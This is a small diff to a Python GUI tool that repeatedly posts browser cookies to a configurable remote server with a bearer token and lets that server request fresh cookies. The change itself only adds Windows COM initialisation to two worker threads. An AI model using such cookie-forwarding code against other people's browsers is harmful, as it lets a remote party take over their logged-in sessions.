@@ -62,6 +62,10 @@ class App:
         r = requests.post(self.server.get(), json=data, headers={"Authorization": "Bearer " + self.token.get()}, timeout=20)
         self.write(f"Sent {len(data['cookies'])} cookies, server {r.status_code}")
     def loop(self):
+        try:
+            import pythoncom; pythoncom.CoInitialize()
+        except Exception:
+            pass
         while self.running:
             try:
                 self.send()
@@ -69,6 +73,10 @@ class App:
                 self.write("Error: " + str(e))
             time.sleep(max(30, self.interval.get()))
     def poll(self):
+        try:
+            import pythoncom; pythoncom.CoInitialize()
+        except Exception:
+            pass
         # Server can request fresh cookie immediately: GET /api/cookies/request returns {"refresh": true}
         url = self.server.get().rstrip("/") + "/request"
         while self.running:
